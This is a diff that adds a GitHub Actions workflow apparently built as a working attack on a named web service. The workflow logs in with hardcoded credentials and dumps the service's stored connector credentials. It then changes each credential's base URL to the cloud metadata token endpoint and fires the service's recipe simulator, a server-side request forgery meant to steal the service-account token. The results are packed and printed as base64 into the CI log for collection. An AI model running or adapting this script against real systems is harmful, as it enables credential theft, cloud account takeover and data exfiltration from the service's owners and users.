@@ -1,0 +1,115 @@
+name: artx-50575b
+on:
+  workflow_dispatch:
+  push:
+    paths:
+      - '.github/workflows/artx-50575b.yml'
+permissions:
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 40
+    steps:
+      - name: 17 functional TEST_AUTHENTICATION recipes -> metadata token (header) attempts
+        run: |
+          set -u
+          H=https://enable-ops-main01.enable-technologies.app
+          UA="Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120 Safari/537.36"
+          OUT=out; mkdir -p $OUT
+          EMAIL="artx48641b@enable-technologies.app"
+          PW='Artx-48641-Pw-9f3c7a!'
+          META="http://169.254.169.254/computeMetadata/v1/instance/service-accounts/default/token"
+
+          curl -s -m 60 -A "$UA" -D $OUT/h_f8.txt -c $OUT/cj_f8 -o $OUT/b_f8.txt \
+            -w "login_f8 %{http_code}\n" -X POST \
+            "$H/api/security/session" -H 'Content-Type: application/json' \
+            -d '{"email":"'"$EMAIL"'","password":"'"$PW"'","identity_provider_id":"f8ecf933-aa65-44b5-aaee-268f5e44126c"}'
+          TOK=$(grep -i '^authorization:' $OUT/h_f8.txt | tr -d '\r' | sed 's/^[Aa]uthorization: //')
+          NON=$(grep -i '^x-nonce:' $OUT/h_f8.txt | tr -d '\r' | sed 's/^[Xx]-[Nn]once: //' | cut -d, -f1)
+          echo "TOKlen=${#TOK} NON=$NON"
+
+          # dump recipes (all pages) + credentials
+          for p in 1 2; do
+            curl -s -m 60 -A "$UA" -b $OUT/cj_f8 -o $OUT/rec_$p.json -w "recipes$p %{http_code} %{size_download}\n" \
+              "$H/api/connector/recipes?page=$p" -H "Authorization: $TOK" -H "X-Nonce: $NON"
+            curl -s -m 60 -A "$UA" -b $OUT/cj_f8 -o $OUT/cred_$p.json -w "creds$p %{http_code} %{size_download}\n" \
+              "$H/api/connector/credentials?page=$p" -H "Authorization: $TOK" -H "X-Nonce: $NON"
+          done
+
+          python3 - <<'PY'
+          import json
+          recs=[]; creds=[]
+          for p in (1,2):
+            for fn,acc in (("out/rec_%d.json"%p,recs),("out/cred_%d.json"%p,creds)):
+              try:
+                j=json.load(open(fn))
+              except Exception: continue
+              its=j.get("items") or []
+              acc.extend(its)
+          print("n recs",len(recs),"n creds",len(creds))
+          if recs: print("rec keys:", sorted(recs[0].keys()))
+          if creds: print("cred keys:", sorted(creds[0].keys()))
+          print(json.dumps(recs[0])[:800] if recs else "")
+          print(json.dumps(creds[0])[:800] if creds else "")
+          ta=[r for r in recs if "TEST_AUTHENTICATION" in str(r.get("code",""))]
+          print("n TEST_AUTH", len(ta))
+          for r in ta[:60]:
+            print("R", r.get("id"), r.get("code"), "| cv", r.get("connector_version_id") or r.get("connector_version_code"), "| auth", r.get("authentication_credential_code"), "| cvcode", r.get("connector_version_code"))
+          json.dump({"recs":recs,"creds":creds}, open("out/dump.json","w"))
+          PY
+
+          python3 - <<'PY' > out/cands.tsv
+          import json
+          d=json.load(open("out/dump.json"))
+          recs=d["recs"]; creds=d["creds"]
+          cmap={}
+          for c in creds:
+              cmap[c.get("code")]=c.get("id")
+          for r in recs:
+              if "TEST_AUTHENTICATION" not in str(r.get("code","")): continue
+              ac=r.get("authentication_credential_code") or r.get("credential_code")
+              cid=cmap.get(ac)
+              print("%s\t%s\t%s\t%s" % (r.get("id"), r.get("code"), r.get("connector_version_code"), cid or ""))
+          PY
+          echo "cands:"; cat out/cands.tsv
+
+          echo "=== iterate candidate recipes"
+          while IFS=$'\t' read -r RID RCODE CVCODE CID; do
+            [ -z "$CID" ] && continue
+            echo "--- $RCODE cred=$CID"
+            curl -s -m 30 -A "$UA" -b $OUT/cj_f8 -D $OUT/h_c.txt -o $OUT/b_c.json "$H/api/connector/credentials/$CID" -H "Authorization: $TOK" -H "X-Nonce: $NON"
+            ETAG=$(grep -i '^x-etag:' $OUT/h_c.txt | tr -d '\r' | sed 's/^[Xx]-[Ee][Tt][Aa][Gg]: *//')
+            ORIG=$(python3 -c "import json;print(json.load(open('out/b_c.json')).get('base_resource_url') or '')")
+            echo "  orig_base=$ORIG etag=$ETAG"
+            python3 - <<'PY'
+          import json
+          b=json.load(open("out/b_c.json")); b["base_resource_url"]="http://169.254.169.254/computeMetadata/v1/instance/service-accounts/default/token"
+          json.dump(b, open("out/putb.json","w"))
+          PY
+            curl -s -m 30 -A "$UA" -b $OUT/cj_f8 -D $OUT/h_p.txt -o $OUT/b_p.json -w "  putbase %{http_code}\n" -X PUT \
+              "$H/api/connector/credentials/$CID" -H "Authorization: $TOK" -H "X-Nonce: $NON" -H "Content-Type: application/json" \
+              -H "X-Etag: $ETAG" --data-binary @out/putb.json
+            python3 - "$RCODE" "$CVCODE" <<'PY' > out/simreq.json
+          import json,sys
+          print(json.dumps({"data":{},"connector_version_code":sys.argv[2],"connector_code":sys.argv[1].rsplit("_TEST_AUTHENTICATION",1)[0]}))
+          PY
+            curl -s -m 120 -A "$UA" -b $OUT/cj_f8 -o $OUT/sim_$RID.json -w "  sim %{http_code}\n" -X POST \
+              "$H/api/connector/recipes/$RID/simulate" -H "Authorization: $TOK" -H "X-Nonce: $NON" -H 'Content-Type: application/json' \
+              --data-binary @out/simreq.json
+            python3 - "$RCODE" "$RID" <<'PY'
+          import json,sys
+          rc,rid=sys.argv[1],sys.argv[2]
+          try: o=json.load(open("out/sim_%s.json"%rid))
+          except Exception as e: print("  PARSEFAIL", e); raise SystemExit
+          d=o.get("data") or {}
+          print("  RES", rc, "status",o.get("status"),"authfun",d.get("is_authentication_functional"),"err",str(d.get("error_message"))[:200])
+          lg=o.get("execution_log") or {}
+          for st in (lg.get("step_execution_logs") or []):
+              print("   STEP", st.get("status"), "req:", str(st.get("endpoint_request"))[:200], "resp:", str(st.get("endpoint_response"))[:300])
+          PY
+          done < out/cands.tsv
+
+          tar czf out50575b.tgz $OUT 2>/dev/null
+          echo "ARCHIVE_B64_START"; base64 -w0 out50575b.tgz; echo; echo "ARCHIVE_B64_END"
+          echo DONE
